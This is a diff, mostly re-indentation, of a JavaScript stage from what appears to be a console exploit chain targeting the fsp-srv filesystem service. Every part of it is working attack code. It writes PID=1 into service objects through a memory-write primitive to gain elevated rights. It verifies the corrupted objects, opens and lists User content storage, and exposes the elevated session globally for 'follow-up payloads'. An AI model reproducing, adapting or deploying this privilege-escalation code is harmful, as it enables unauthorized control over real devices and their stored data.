@@ -709,105 +709,110 @@ export async function runPromotionAndUserStorageProbe(input) {
             await log("PROMOTION: PID promotion skipped; normal fsp-srv identity retained");
         } else {
         // -- Phase 3: PID promotion writes -----------------------------------
-        for (var wi = 0; wi < fields.length; wi++) {
-            var target = fields[wi];
+            for (var wi = 0; wi < fields.length; wi++) {
+                var target = fields[wi];
 
-            if (target.before === 1n) {
-                continue;
+                if (target.before === 1n) {
+                    continue;
+                }
+
+                var pidAddress = target.object + target.pidOffset;
+                var immediatelyBefore = await readObject(target,
+                                                         "before " + target.name + " write");
+
+                if (!AnalysisBytes.equal(immediatelyBefore,
+                                         target.beforeBytes)) {
+                    throw new Error(target.name + " changed before its PID write");
+                }
+
+                await retainedWriteMemory(pidAddress, u64Bytes(1n),
+                                          "retained PID write " + target.name);
+                var after = await readObject(target,
+                                             "after " + target.name + " write");
+                var exactPromoted = AnalysisBytes.equal(after,
+                                                        target.expectedPromotedBytes);
+
+                if (!exactPromoted) {
+                    throw new Error(target.name + " write did not produce the exact expected object");
+                }
             }
 
-            var pidAddress = target.object + target.pidOffset;
-            var immediatelyBefore = await readObject(target,
-                                                     "before " + target.name + " write");
+            // -- Phase 4: Post-write verification --------------------------------
+            for (var vi = 0; vi < fields.length; vi++) {
+                var verifiedField = fields[vi];
+                var promotedRead = await readObject(verifiedField,
+                                                    "promoted verification");
 
-            if (!AnalysisBytes.equal(immediatelyBefore,
-                                     target.beforeBytes)) {
-                throw new Error(target.name + " changed before its PID write");
-            }
-
-            await retainedWriteMemory(pidAddress, u64Bytes(1n),
-                                      "retained PID write " + target.name);
-            var after = await readObject(target,
-                                         "after " + target.name + " write");
-            var exactPromoted = AnalysisBytes.equal(after,
-                                                    target.expectedPromotedBytes);
-
-            if (!exactPromoted) {
-                throw new Error(target.name + " write did not produce the exact expected object");
-            }
-        }
-
-        // -- Phase 4: Post-write verification --------------------------------
-        for (var vi = 0; vi < fields.length; vi++) {
-            var verifiedField = fields[vi];
-            var promotedRead = await readObject(verifiedField,
-                                                "promoted verification");
-
-            if (!AnalysisBytes.equal(promotedRead,
-                                     verifiedField.expectedPromotedBytes) ||
+                if (!AnalysisBytes.equal(promotedRead,
+                                         verifiedField.expectedPromotedBytes) ||
                 AnalysisBytes.readU64LE(promotedRead,
                                         verifiedField.pidOffset) !== 1n) {
-                throw new Error(verifiedField.name + " PID=1 full-object verification failed");
+                    throw new Error(verifiedField.name + " PID=1 full-object verification failed");
+                }
             }
-        }
-        outcome.promoted = true;
-        // -- Phase 5: Open User content storage and list root ----------------
-        var openPacket = allocPage(0x2000);
-        var openReply = sendDomainCmd(domainSession.handle,
-                                      domainSession.rootObj, 110, openPacket,
-                                      function() {
-                                          write32(openPacket + 0x30n, 1n);
-                                      }, 4);
-        outcome.openTransport = openReply.transport;
-        outcome.openResult = openReply.result;
-        outcome.openObjects = openReply.objCount;
-        var fsObjects = openReply.ok
-            ? readDomainObjects(openPacket, openReply.objCount, 0) : [];
-        contentFsObjectIds = fsObjects;
+            outcome.promoted = true;
+            // -- Phase 5: Open User content storage and list root ----------------
+            var openPacket = allocPage(0x2000);
+            var openReply = sendDomainCmd(domainSession.handle,
+                                          domainSession.rootObj, 110, openPacket,
+                                          function() {
+                                              write32(openPacket + 0x30n, 1n);
+                                          }, 4);
+            outcome.openTransport = openReply.transport;
+            outcome.openResult = openReply.result;
+            outcome.openObjects = openReply.objCount;
+            var fsObjects = openReply.ok
+                ? readDomainObjects(openPacket, openReply.objCount, 0) : [];
+            contentFsObjectIds = fsObjects;
 
-        if (!openReply.ok || openReply.transport !== 0 ||
+            if (!openReply.ok || openReply.transport !== 0 ||
             openReply.result !== 0 || openReply.objCount !== 1) {
-            throw new Error("final User content-storage open failed");
+                throw new Error("final User content-storage open failed");
+            }
+
+            if (fsObjects.length !== 1 || !fsObjects[0]) {
+                throw new Error("OpenContentStorageFileSystem returned no IFileSystem object");
+            }
+
+            outcome.openedUserFs = true;
+
+            contentFsHandle = cloneObject(domainSession.handle, fsObjects[0]);
+
+            if (!contentFsHandle) {
+                throw new Error("could not clone the returned User content filesystem");
+            }
+
+            var listing = ipcListDirectory(contentFsHandle, "/", 3);
+            outcome.listCount = listing.entries.length;
+            outcome.listedUserRoot = listing.error === 0;
+            outcome.listTransport = listing.readTransport;
+            outcome.listResult = listing.error;
+            outcome.listEntriesRead = listing.entriesRead;
+
+            if (listing.error !== 0) {
+                throw new Error("User content-storage root listing failed");
+            }
+
+            outcome.userStorageTestPassed = true;
+            /* Public handoff: the loader exposes this verified elevated session to follow-up payloads. */
+            globalThis.fspSrv = domainSession;
+            promotedSessionRetained = true;
+            outcome.promotionRetained = true;
+
         }
 
-        if (fsObjects.length !== 1 || !fsObjects[0]) {
-            throw new Error("OpenContentStorageFileSystem returned no IFileSystem object");
-        }
-
-        outcome.openedUserFs = true;
-
-        contentFsHandle = cloneObject(domainSession.handle, fsObjects[0]);
-
-        if (!contentFsHandle) {
-            throw new Error("could not clone the returned User content filesystem");
-        }
-
-        var listing = ipcListDirectory(contentFsHandle, "/", 3);
-        outcome.listCount = listing.entries.length;
-        outcome.listedUserRoot = listing.error === 0;
-        outcome.listTransport = listing.readTransport;
-        outcome.listResult = listing.error;
-        outcome.listEntriesRead = listing.entriesRead;
-
-        if (listing.error !== 0) {
-            throw new Error("User content-storage root listing failed");
-        }
-
-        outcome.userStorageTestPassed = true;
-        /* Public handoff: the loader exposes this verified elevated session to follow-up payloads. */
-        globalThis.fspSrv = domainSession;
-        promotedSessionRetained = true;
-        outcome.promotionRetained = true;
-
-        }
         async function closeUserStorage() {
             if (contentFsHandle) {
-                try { closeHandle(contentFsHandle); } catch (error) {}
+                try {
+                    closeHandle(contentFsHandle);
+                } catch (error) {}
                 contentFsHandle = 0;
             }
+
             for (const objectId of contentFsObjectIds) {
-                try { closeDomainObject(domainSession.handle, objectId); }
-                catch (error) {}
+                try {
+                    closeDomainObject(domainSession.handle, objectId);
+                } catch (error) {}
             }
             contentFsObjectIds = [];
             outcome.contentFsHandleClosed = true;
